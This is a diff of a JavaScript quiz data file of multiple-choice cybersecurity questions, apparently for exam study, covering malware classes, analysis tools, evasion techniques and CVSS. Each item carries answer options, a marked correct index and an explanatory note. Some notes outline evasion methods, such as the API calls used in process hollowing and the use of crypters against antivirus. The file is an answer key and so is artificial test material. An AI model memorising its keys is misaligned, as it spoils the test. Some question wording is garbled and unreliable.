     {
      "number": 110,
@@ -4632,14 +5236,20 @@ window.DESCRIPTION_SOURCE = {
       "What malware classification describes malicious code embedded inside Microsoft Word or Excel documents using Visual Basic for Applications (VBA)?"
      ],
      "options": [
+      "Macro Virus",
+      "Boot Sector Virus",
+      "Cluster Virus",
+      "Web Scripting Virus"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Macro Viruses are written in macro programming languages (VBA) and embedded inside Microsoft Office document files.",
+     "id_options": [
       "IoT trojans",
       "Rootkit Trojan",
       "Regular patch management",
       "Macro Virus"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Macro Viruses are written in macro programming languages (VBA) and embedded inside Microsoft Office document files."
+     ]
     },
     {
      "number": 111,
@@ -4648,14 +5258,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of malware attack encrypts victim files and demands cryptocurrency payments to receive decryption keys?"
      ],
      "options": [
+      "Spyware",
+      "Rootkit",
+      "Ransomware",
+      "Adware"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Ransomware encrypts user files and demands extortion payments for decryption keys.",
+     "id_options": [
       "Ghidra",
       "Ransomware",
       "Crypter",
       "Macro virus"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Ransomware encrypts user files and demands extortion payments for decryption keys."
+     ]
     },
     {
      "number": 112,
@@ -4664,14 +5280,20 @@ window.DESCRIPTION_SOURCE = {
       "Which malware component unpacks an embedded payload directly into RAM to prevent signature-based antivirus scanners from inspecting it on disk?"
      ],
      "options": [
+      "Downloader",
+      "Obfuscator",
+      "Dropper",
+      "Binder"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Droppers extract and execute hidden payloads directly in memory to bypass disk signature scanning.",
+     "id_options": [
       "Black hat search engine optimization",
       "Binder",
       "Camouflage viruses",
       "Dropper"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Droppers extract and execute hidden payloads directly in memory to bypass disk signature scanning."
+     ]
     },
     {
      "number": 113,
@@ -4681,13 +5303,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Incapable of detecting new zero-day malware or obfuscated variants missing from signature databases",
-      "Isolate the affected system and follow incident response procedures",
-      "Software designed to perform unauthorized or malicious activities",
-      "5 → 1 → 3 → 6 → 2 → 4"
+      "Unable to detect any malware that is already in its database",
+      "Requires the malware to be executed in a sandbox first",
+      "Generates a very high number of false positives on known good files"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Signature-based detection relies on known hash/byte patterns and cannot detect novel zero-day malware or custom obfuscated binaries."
+     "note": "Signature-based detection relies on known hash/byte patterns and cannot detect novel zero-day malware or custom obfuscated binaries.",
+     "id_options": [
+      "Incapable of detecting new zero-day malware or obfuscated variants missing from signature databases",
+      "Isolate the affected system and follow incident response procedures",
+      "Software designed to perform unauthorized or malicious activities",
+      "5 → 1 → 3 → 6 → 2 → 4"
+     ]
     },
     {
      "number": 114,
@@ -4696,14 +5324,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of virus changes its encryption key every time it infects a new host file while keeping its core payload intact?"
      ],
      "options": [
+      "Multipartite Virus",
+      "Metamorphic Virus",
+      "Polymorphic Virus",
+      "Cavity Virus"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Polymorphic viruses alter their encryption keys and decryption routine signatures on every infection.",
+     "id_options": [
       "Polymorphic Virus",
       "Rogue applications",
       "Firewall",
       "Polymorphic Malware"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Polymorphic viruses alter their encryption keys and decryption routine signatures on every infection."
+     ]
     },
     {
      "number": 115,
@@ -4712,14 +5346,20 @@ window.DESCRIPTION_SOURCE = {
       "What section of a Windows PE file header contains application icons, images, and embedded resource binaries?"
      ],
      "options": [
+      ".text",
+      ".rsrc",
+      ".data",
+      ".reloc"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The .rsrc (Resource) section stores application assets such as icons, dialog boxes, and embedded files.",
+     "id_options": [
       ".rsrc",
       "Remote Access Trojan (RAT) / Backdoor",
       "Email-based propagation",
       "Black hat search engine optimization"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The .rsrc (Resource) section stores application assets such as icons, dialog boxes, and embedded files."
+     ]
     },
     {
      "number": 116,
@@ -4728,14 +5368,20 @@ window.DESCRIPTION_SOURCE = {
       "What isolated environment is used by malware analysts to execute untrusted malware samples safely without risking infection to production systems?"
      ],
      "options": [
+      "Sandbox Environment",
+      "Demilitarized Zone",
+      "Honeypot Network",
+      "Staging Server"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "A Sandbox is an isolated virtual machine environment used for safe dynamic malware execution and behavioral recording.",
+     "id_options": [
       "Downloader",
       "Spam emails",
       "Multipartite viruses",
       "Sandbox Environment"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "A Sandbox is an isolated virtual machine environment used for safe dynamic malware execution and behavioral recording."
+     ]
     },
     {
      "number": 117,
@@ -4744,14 +5390,20 @@ window.DESCRIPTION_SOURCE = {
       "Which malware analysis phase involves examining file hashes, PE headers, and strings without launching the executable?"
      ],
      "options": [
+      "Static Analysis",
+      "Memory Forensics",
+      "Behavior Monitoring",
+      "Dynamic Analysis"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Static Analysis inspects binary metadata, strings, and disassemblies without executing the malware.",
+     "id_options": [
       "Stealth virus",
       "Transient virus",
       "Process Monitor (ProcMon)",
       "Static Analysis"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Static Analysis inspects binary metadata, strings, and disassemblies without executing the malware."
+     ]
     },
     {
      "number": 118,
@@ -4760,14 +5412,20 @@ window.DESCRIPTION_SOURCE = {
       "What software utility encrypts a malicious binary to render it Fully Undetectable (FUD) by traditional signature antivirus engines?"
      ],
      "options": [
+      "Crypter",
+      "Packer",
+      "Binder",
+      "Obfuscated Dropper"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Crypters encrypt and obfuscate executables to achieve FUD status against antivirus software.",
+     "id_options": [
       "Black hat search engine optimization",
       "Crypter",
       "Data backup",
       "Firewall"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Crypters encrypt and obfuscate executables to achieve FUD status against antivirus software."
+     ]
     },
     {
      "number": 119,
@@ -4776,14 +5434,20 @@ window.DESCRIPTION_SOURCE = {
       "What principle of security architecture mandates that web server processes (httpd, nginx, w3wp.exe) run under isolated accounts with minimum required operating system permissions?"
      ],
      "options": [
-      "Botnet Trojan",
-      "Defacement trojans",
-      "Phishing emails",
+      "Principle of Separation of Duties",
+      "Principle of Open Design",
+      "Principle of Defense in Depth",
       "Principle of Least Privilege"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "The Principle of Least Privilege ensures that if a web server process is compromised, the attacker cannot access underlying OS files."
+     "note": "The Principle of Least Privilege ensures that if a web server process is compromised, the attacker cannot access underlying OS files.",
+     "id_options": [
+      "Botnet Trojan",
+      "Defacement trojans",
+      "Phishing emails",
+      "Principle of Least Privilege"
+     ]
     },
     {
      "number": 120,
@@ -4792,14 +5456,20 @@ window.DESCRIPTION_SOURCE = {
       "Which rootkit is characterized by its function of adding code and/or replacing some of the operating- system kernel code to obscure a backdoor on a system?"
      ],
      "options": [
+      "Hypervisor-level rootkit",
+      "User-mode rootkit",
+      "Kernel-level rootkit",
+      "Library-level rootkit"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Kernel-Level Rootkit - Add malicious code or replaces the original OS kernel and device driver codes.They are difficult to detect and can intercept or subvert the operation of an OS.",
+     "id_options": [
       "Metamorphic virus",
       "Unexpected system slowdowns and unusual network activity",
       "Kernel-level rootkit",
       "Removable media propagation"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Kernel-Level Rootkit - Add malicious code or replaces the original OS kernel and device driver codes.They are difficult to detect and can intercept or subvert the operation of an OS."
+     ]
     },
     {
      "number": 121,
@@ -4808,14 +5478,20 @@ window.DESCRIPTION_SOURCE = {
       "What kind of detection techniques is being used in antivirus softwares that identifies malware by collecting data from multiple protected systems and instead of analyzing files locally it's made on the premiers environment"
      ],
      "options": [
+      "Honeypot based",
+      "Heuristics based",
+      "VCloud based",
+      "Behavioral based"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "Web scripting virus",
       "Spear-phishing sites",
       "Shamoon",
       "VCloud based"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 122,
@@ -4824,14 +5500,20 @@ window.DESCRIPTION_SOURCE = {
       "Which type of malware spreads from one system to another or from one network to another and causes similar types of damage as viruses do to the infected system?"
      ],
      "options": [
+      "Rootkit",
+      "Trojan",
+      "Adware",
+      "Worm"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "Companion virus",
       "Native applications",
       "Worm",
       "Add-on virus"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 123,
@@ -4840,14 +5522,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of virus is most likely to remain undetected by antivirus software?"
      ],
      "options": [
+      "Macro virus",
+      "Boot sector virus",
+      "File-extension virus",
+      "Stealth virus"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "Remote Access Trojan (RAT)",
       "Stealth virus",
       "Registry manipulation",
       "Principle of least privilege"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 124,
@@ -4856,14 +5544,20 @@ window.DESCRIPTION_SOURCE = {
       "The network users are complaining because their system are slowing down. Further, every time they attempt to go a website, they receive a series of pop-ups with advertisements. What types of malware have the system been infected with?"
      ],
      "options": [
+      "Trojan",
+      "Adware",
+      "Spyware",
+      "Virus"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Adware, or advertising supported computer code, is computer code that displays unwanted advertisements on your pc. Adware programs can tend to serve you pop-up ads, will modification your browser’s homepage, add spyware and simply bombard your device with advertisements. Adware may be a additional summary name for doubtless unwanted programs.",
+     "id_options": [
       "Ghidra",
       "Adware",
       "Process Monitor (ProcMon)",
       "Trojan horse"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Adware, or advertising supported computer code, is computer code that displays unwanted advertisements on your pc. Adware programs can tend to serve you pop-up ads, will modification your browser’s homepage, add spyware and simply bombard your device with advertisements. Adware may be a additional summary name for doubtless unwanted programs."
+     ]
     },
     {
      "number": 125,
@@ -4872,14 +5566,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following programs is usually targeted at Microsoft Office products?"
      ],
      "options": [
+      "Multipart virus",
+      "Polymorphic virus",
+      "Macro virus",
+      "Boot sector virus"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A Macro virus is a type of malware that specifically targets the macro functionality in Microsoft Office products like Word, Excel, and Access. Macros are small programs or scripts that automate tasks in Office documents. When a user opens a document with a macro virus, the virus can execute malicious code, often without the user realizing it.",
+     "id_options": [
       "Macro virus",
       "Downloader",
       "Stealth virus",
       "Social engineered click-jacking"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A Macro virus is a type of malware that specifically targets the macro functionality in Microsoft Office products like Word, Excel, and Access. Macros are small programs or scripts that automate tasks in Office documents. When a user opens a document with a macro virus, the virus can execute malicious code, often without the user realizing it."
+     ]
     },
     {
      "number": 126,
@@ -4888,14 +5588,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of trojan masquerades as legitimate software while opening an unauthorized covert backdoor that gives an attacker full remote GUI and command execution over the victim system?"
      ],
      "options": [
+      "Remote Access Trojan (RAT)",
+      "Downloader Trojan",
+      "Banking Trojan",
+      "Defacement Trojan"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "RATs (such as PoisonIvy, DarkComet, or njRAT) establish an outbound connection to an attacker's command-and-control (C2) server. They provide attackers with desktop screen monitoring, webcam recording, keylogging, file transfer, and remote command shell capabilities.",
+     "id_options": [
       "RegShot",
       "Remote Access Trojan (RAT)",
       "Backdoor trojans",
       "Process Monitor (ProcMon)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "RATs (such as PoisonIvy, DarkComet, or njRAT) establish an outbound connection to an attacker's command-and-control (C2) server. They provide attackers with desktop screen monitoring, webcam recording, keylogging, file transfer, and remote command shell capabilities."
+     ]
     },
     {
      "number": 127,
@@ -4904,14 +5610,20 @@ window.DESCRIPTION_SOURCE = {
       "What highly covert class of malware operates at Ring 0 of the operating system, hooking kernel system calls to hide its files, network sockets, and processes from antivirus software and Task Manager?"
      ],
      "options": [
+      "Library-Level Rootkit",
+      "Kernel-Mode Rootkit",
+      "Bootloader-Level Rootkit",
+      "User-Mode Rootkit"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Kernel rootkits modify kernel dispatch tables (such as the System Service Descriptor Table / SSDT on Windows) or replace kernel modules (LKM on Linux). When security tools query the OS to list active processes, the rootkit intercepts the call and filters itself out, making it completely invisible to userland inspection tools.",
+     "id_options": [
       "Armored virus",
       "Dropper",
       "Kernel-Mode Rootkit",
       "Polymorphic virus"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Kernel rootkits modify kernel dispatch tables (such as the System Service Descriptor Table / SSDT on Windows) or replace kernel modules (LKM on Linux). When security tools query the OS to list active processes, the rootkit intercepts the call and filters itself out, making it completely invisible to userland inspection tools."
+     ]
     },
     {
      "number": 128,
@@ -4920,14 +5632,20 @@ window.DESCRIPTION_SOURCE = {
       "What destructive malware extortion scheme encrypts user documents using asymmetric/symmetric ciphers and demands a cryptocurrency ransom for the private decryption key?"
      ],
      "options": [
-      "Spyware",
-      "Downloader",
-      "System or boot-sector viruses",
+      "Wiper Malware (destroys data with no ransom)",
+      "Scareware (fake antivirus pop-ups)",
+      "Spyware (keyloggers and screen capture)",
       "Ransomware (e.g., WannaCry, LockBit, BlackCat)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Modern ransomware generates a unique AES key to encrypt files locally on the victim's hard drives and network shares, and then encrypts that AES key with an attacker-controlled RSA/ECC public key. Without the attacker's private key, cryptographic decryption is mathematically impossible."
+     "note": "Modern ransomware generates a unique AES key to encrypt files locally on the victim's hard drives and network shares, and then encrypts that AES key with an attacker-controlled RSA/ECC public key. Without the attacker's private key, cryptographic decryption is mathematically impossible.",
+     "id_options": [
+      "Spyware",
+      "Downloader",
+      "System or boot-sector viruses",
+      "Ransomware (e.g., WannaCry, LockBit, BlackCat)"
+     ]
     },
     {
      "number": 129,
@@ -4936,14 +5654,20 @@ window.DESCRIPTION_SOURCE = {
       "What malware execution technique operates entirely in volatile RAM using native system tools like PowerShell and WMI without dropping an executable file onto the physical disk?"
      ],
      "options": [
-      "WannaCry",
-      "Ransomware",
-      "Worm",
+      "Cavity Virus",
+      "Boot Sector Virus",
+      "Macro Virus",
       "Fileless Malware"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Fileless malware injects payload scripts directly into memory via command-line arguments, registry keys, or Windows Management Instrumentation (WMI) event subscriptions. Because no malicious binary is written to disk, legacy signature-based antivirus scanners that inspect filesystem write operations fail to detect it."
+     "note": "Fileless malware injects payload scripts directly into memory via command-line arguments, registry keys, or Windows Management Instrumentation (WMI) event subscriptions. Because no malicious binary is written to disk, legacy signature-based antivirus scanners that inspect filesystem write operations fail to detect it.",
+     "id_options": [
+      "WannaCry",
+      "Ransomware",
+      "Worm",
+      "Fileless Malware"
+     ]
     },
     {
      "number": 130,
@@ -4952,14 +5676,20 @@ window.DESCRIPTION_SOURCE = {
       "What process injection technique spawns a legitimate Windows process in a suspended state, unmaps its executable memory, and replaces it with malicious code before resuming execution?"
      ],
      "options": [
+      "Process Hollowing (Process Replacement)",
+      "Reflective Loading (In-Memory Module)",
+      "DLL Injection (Remote Thread Creation)",
+      "Process Doppelgänging (NTFS Transaction Abuse)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Process Hollowing creates a benign process (like svchost.exe) in a suspended state using CreateProcess(CREATE_SUSPENDED). The malware unmaps the legitimate code using NtUnmapViewOfSection, allocates memory with VirtualAllocEx, writes malicious shellcode, and calls ResumeThread. Task Manager shows svchost.exe, masking the malware.",
+     "id_options": [
       "Shell virus",
       "Process Hollowing (Process Replacement)",
       "Dormant Phase",
       "File virus"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Process Hollowing creates a benign process (like svchost.exe) in a suspended state using CreateProcess(CREATE_SUSPENDED). The malware unmaps the legitimate code using NtUnmapViewOfSection, allocates memory with VirtualAllocEx, writes malicious shellcode, and calls ResumeThread. Task Manager shows svchost.exe, masking the malware."
+     ]
     },
     {
      "number": 131,
@@ -4968,14 +5698,20 @@ window.DESCRIPTION_SOURCE = {
       "What evasion technique alters the encryption key, decryptor stub, and internal appearance of a malware payload on every single infection while maintaining identical underlying functionality?"
      ],
      "options": [
+      "Polymorphic Malware",
+      "Stealth Malware",
+      "Metamorphic Malware",
+      "Armored Malware"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Polymorphic malware encrypts its primary body with a different random key on each replication cycle and generates a completely different decryption routine (using variable substitution and junk instructions). Because its file hash and byte signatures change with every infection, static signature-based detection fails.",
+     "id_options": [
       "Fileless Malware",
       "Polymorphic Malware",
       "Torrent",
       "Botnet trojans"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Polymorphic malware encrypts its primary body with a different random key on each replication cycle and generates a completely different decryption routine (using variable substitution and junk instructions). Because its file hash and byte signatures change with every infection, static signature-based detection fails."
+     ]
     },
     {
      "number": 132,
@@ -4984,14 +5720,20 @@ window.DESCRIPTION_SOURCE = {
       "What header table in a Windows Portable Executable (PE) binary lists the external DLL functions called by the program, providing immediate static intelligence about its capabilities?"
      ],
      "options": [
+      "Import Address Table (IAT)",
+      "Relocation Table",
+      "Section Table",
+      "Export Address Table (EAT)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The IAT reveals the Windows API functions requested by the executable. For example, if a suspected file imports WSAStartup, InternetOpenUrl, CreateRemoteThread, and WriteProcessMemory, static analysis indicates network communications and process injection capabilities.",
+     "id_options": [
       "Defacement trojans",
       "Social engineered click-jacking",
       "Import Address Table (IAT)",
       "Black hat search engine optimization"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The IAT reveals the Windows API functions requested by the executable. For example, if a suspected file imports WSAStartup, InternetOpenUrl, CreateRemoteThread, and WriteProcessMemory, static analysis indicates network communications and process injection capabilities."
+     ]
     },
     {
      "number": 133,
@@ -5000,14 +5742,20 @@ window.DESCRIPTION_SOURCE = {
       "What Sysinternals utility monitors and logs real-time Windows filesystem, registry, process, and thread activity in granular detail during dynamic malware analysis?"
      ],
      "options": [
+      "Process Monitor (ProcMon)",
+      "Autoruns",
+      "Process Explorer (ProcExp)",
+      "TCPView"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "ProcMon combines the legacy Filemon and Regmon utilities into an essential malware triage tool. Analysts filter events by process name to capture every file written, registry persistence key modified (e.g., Run keys), and DLL loaded during malware execution.",
+     "id_options": [
       "YARA Rules",
       "Process Monitor (ProcMon)",
       "Multipartite virus",
       "Ransomware (e.g., WannaCry, LockBit, BlackCat)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "ProcMon combines the legacy Filemon and Regmon utilities into an essential malware triage tool. Analysts filter events by process name to capture every file written, registry persistence key modified (e.g., Run keys), and DLL loaded during malware execution."
+     ]
     },
     {
      "number": 134,
@@ -5016,14 +5764,20 @@ window.DESCRIPTION_SOURCE = {
       "What NSA-developed open-source software reverse engineering suite provides decompilation of x86, ARM, and MIPS binaries into readable C code?"
      ],
      "options": [
+      "Ghidra",
+      "radare2",
+      "IDA Free",
+      "OllyDbg"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Released by the National Security Agency in 2019, Ghidra includes a full-featured GUI, interactive disassembler, and a decompiler that converts assembly bytecode into human-readable C pseudocode, supporting advanced malware reverse engineering.",
+     "id_options": [
       "Cavity virus",
       "Packer",
       "Ghidra",
       "Native applications"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Released by the National Security Agency in 2019, Ghidra includes a full-featured GUI, interactive disassembler, and a decompiler that converts assembly bytecode into human-readable C pseudocode, supporting advanced malware reverse engineering."
+     ]
     },
     {
      "number": 135,
@@ -5949,14 +6703,20 @@ window.DESCRIPTION_SOURCE = {
       "What US government vulnerability database maintained by NIST provides official CVSS scoring calculations, vulnerability analysis, and vendor fix links?"
      ],
      "options": [
+      "CWE (Common Weakness Enumeration)",
+      "CVE (Common Vulnerabilities and Exposures)",
+      "NVD (National Vulnerability Database)",
+      "Exploit-DB (Exploit Database)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The NVD (National Vulnerability Database) maintained by NIST provides official CVSS scores, impact metrics, and technical analysis for CVE records.",
+     "id_options": [
       "NVD (National Vulnerability Database)",
       "Application assessment",
       "Nikto (nikto -h http://target.com)",
       "Common Vulnerabilities and Exposures (CVE)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The NVD (National Vulnerability Database) maintained by NIST provides official CVSS scores, impact metrics, and technical analysis for CVE records."
+     ]
     },
     {
      "number": 197,
@@ -5965,14 +6725,20 @@ window.DESCRIPTION_SOURCE = {
       "Which CVSS v3.1 Base Metric evaluates whether a successfully exploited vulnerability allows an attacker to impact resources beyond the authorization scope of the vulnerable component?"
      ],
      "options": [
+      "Scope (S)",
+      "Attack Complexity (AC)",
+      "Attack Vector (AV)",
+      "Privileges Required (PR)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The Scope (S) metric measures whether a vulnerability in one software component impacts resources managed by a different security authority (e.g., hypervisor breakout Scope: Changed).",
+     "id_options": [
       "MITRE Corporation",
       "Vulnerability verification",
       "Scope (S)",
       "Nessus"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The Scope (S) metric measures whether a vulnerability in one software component impacts resources managed by a different security authority (e.g., hypervisor breakout Scope: Changed)."
+     ]
     },
     {
      "number": 198,
@@ -5981,14 +6747,20 @@ window.DESCRIPTION_SOURCE = {
       "Which open-source vulnerability scanner is developed and maintained by Greenbone Networks as a free alternative to commercial enterprise scanners?"
      ],
      "options": [
+      "Qualys",
+      "Nessus",
+      "OpenVAS",
+      "Nexpose"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "OpenVAS (Open Vulnerability Assessment System) is a full-featured open-source scanner maintained by Greenbone Networks.",
+     "id_options": [
       "CVSS",
       "OpenVAS",
       "Network-based assessment",
       "NVD (National Vulnerability Database)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "OpenVAS (Open Vulnerability Assessment System) is a full-featured open-source scanner maintained by Greenbone Networks."
+     ]
     },
     {
      "number": 199,
@@ -5997,14 +6769,20 @@ window.DESCRIPTION_SOURCE = {
       "What authority maintains the standardized Common Vulnerabilities and Exposures (CVE) dictionary?"
      ],
      "options": [
+      "OWASP Foundation",
+      "CISA",
+      "MITRE Corporation",
+      "NIST"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The MITRE Corporation maintains the standardized CVE dictionary under sponsorship from CISA.",
+     "id_options": [
       "Common Vulnerabilities and Exposures (CVE)",
       "False Negative (Unreported real vulnerability)",
       "Verification & Rescanning",
       "MITRE Corporation"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The MITRE Corporation maintains the standardized CVE dictionary under sponsorship from CISA."
+     ]
     },
     {
      "number": 200,
@@ -6013,14 +6791,20 @@ window.DESCRIPTION_SOURCE = {
       "What score range in CVSS v3.1 represents a High severity rating?"
      ],
      "options": [
+      "0.1 – 3.9",
+      "4.0 – 6.9",
+      "7.0 – 8.9",
+      "9.0 – 10.0"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "CVSS v3.1 severity score ranges are: Critical (9.0-10.0), High (7.0-8.9), Medium (4.0-6.9), Low (0.1-3.9), and None (0.0).",
+     "id_options": [
       "4.0 to 6.9",
       "9.0 to 10.0",
       "7.0 – 8.9",
       "0.1 to 3.9"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "CVSS v3.1 severity score ranges are: Critical (9.0-10.0), High (7.0-8.9), Medium (4.0-6.9), Low (0.1-3.9), and None (0.0)."
+     ]
     },
     {
      "number": 201,
@@ -6029,14 +6813,20 @@ window.DESCRIPTION_SOURCE = {
       "What catalog published by CISA provides a authoritative list of vulnerabilities actively exploited in the wild by threat actors?"
      ],
      "options": [
+      "NVD (National Vulnerability Database)",
+      "CISA KEV (Known Exploited Vulnerabilities Catalog)",
+      "CAPEC (Common Attack Pattern Enumeration)",
+      "CWE Top 25 (Common Weakness Enumeration)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The CISA Known Exploited Vulnerabilities (KEV) catalog lists vulnerabilities that have been confirmed to be actively exploited in real-world attacks.",
+     "id_options": [
       "Nessus",
       "CISA KEV (Known Exploited Vulnerabilities Catalog)",
       "Medium",
       "National Vulnerability Database (NVD)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The CISA Known Exploited Vulnerabilities (KEV) catalog lists vulnerabilities that have been confirmed to be actively exploited in real-world attacks."
+     ]
     },
     {
      "number": 202,
@@ -6045,14 +6835,20 @@ window.DESCRIPTION_SOURCE = {
       "Which scanner result represents the highest security risk to an enterprise?"
      ],
      "options": [
-      "Base metrics",
-      "Environmental metric",
-      "Medium",
+      "True Negative (No issue reported and none exists)",
+      "False Positive (Reported issue that does not exist)",
+      "True Positive (Reported real vulnerability)",
       "False Negative (Unreported real vulnerability)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "False Negatives pose the greatest security risk because the organization is unaware of a real vulnerability, leaving systems unpatched and vulnerable to exploitation."
+     "note": "False Negatives pose the greatest security risk because the organization is unaware of a real vulnerability, leaving systems unpatched and vulnerable to exploitation.",
+     "id_options": [
+      "Base metrics",
+      "Environmental metric",
+      "Medium",
+      "False Negative (Unreported real vulnerability)"
+     ]
     },
     {
      "number": 203,
@@ -6061,14 +6857,20 @@ window.DESCRIPTION_SOURCE = {
       "What metric in CVSS v3.1 measures the level of human interaction required for an exploit to succeed (such as getting a victim to click a phishing link)?"
      ],
      "options": [
+      "Scope (S)",
+      "User Interaction (UI)",
+      "Attack Complexity (AC)",
+      "Privileges Required (PR)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The User Interaction (UI) metric measures whether a human victim must actively participate for the exploit to trigger (UI:N for None, UI:R for Required).",
+     "id_options": [
       "CVSS",
       "Nessus",
       "User Interaction (UI)",
       "Application assessment"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The User Interaction (UI) metric measures whether a human victim must actively participate for the exploit to trigger (UI:N for None, UI:R for Required)."
+     ]
     },
     {
      "number": 204,
@@ -6077,14 +6879,20 @@ window.DESCRIPTION_SOURCE = {
       "What phase of the Vulnerability Management Lifecycle involves verifying that deployed patches successfully resolved previously detected vulnerabilities?"
      ],
      "options": [
+      "Identification & Asset Discovery",
+      "Risk Prioritization",
+      "Remediation",
+      "Verification & Rescanning"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The Verification phase rescans target systems to confirm that applied security patches effectively remediated the vulnerability.",
+     "id_options": [
       "Nikto (nikto -h http://target.com)",
       "Verification & Rescanning",
       "Credentialed assessment",
       "Common Vulnerabilities and Exposures (CVE)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The Verification phase rescans target systems to confirm that applied security patches effectively remediated the vulnerability."
+     ]
     },
     {
      "number": 205,
@@ -6093,14 +6901,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Commercial Vulnerability Scanner is developed by Tenable?"
      ],
      "options": [
+      "Qualys VMDR",
+      "Nexpose",
+      "Nessus",
+      "OpenVAS"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Nessus is Tenable's flagship vulnerability scanning platform.",
+     "id_options": [
       "Nessus",
       "Temporal metric",
       "Application assessment",
       "OpenVAS"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Nessus is Tenable's flagship vulnerability scanning platform."
+     ]
     },
     {
      "number": 206,
@@ -6109,14 +6923,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of scanner deployment passively captures network traffic using SPAN port mirroring to discover vulnerable services without generating network probes?"
      ],
      "options": [
+      "Active Network Vulnerability Scanner",
+      "Passive Vulnerability Scanner",
+      "Credentialed Vulnerability Scanner",
+      "Agent-Based Vulnerability Scanner"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Passive Vulnerability Scanners monitor mirrored network traffic in real-time to detect exposed software and vulnerabilities without sending active probes.",
+     "id_options": [
       "Passive Vulnerability Scanner",
       "CISA KEV (Known Exploited Vulnerabilities Catalog)",
       "Environmental metrics",
       "Common Vulnerabilities and Exposures"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Passive Vulnerability Scanners monitor mirrored network traffic in real-time to detect exposed software and vulnerabilities without sending active probes."
+     ]
     },
     {
      "number": 207,
@@ -6125,14 +6945,20 @@ window.DESCRIPTION_SOURCE = {
       "What CVSS metric value indicates that an exploit requires zero prior authentication privileges to execute?"
      ],
      "options": [
-      "Availability (A:H)",
-      "High",
-      "Low",
+      "UI:N",
+      "PR:H",
+      "AC:L",
       "PR:N"
      ],
      "correct_index": 3,
      "origin": "description",
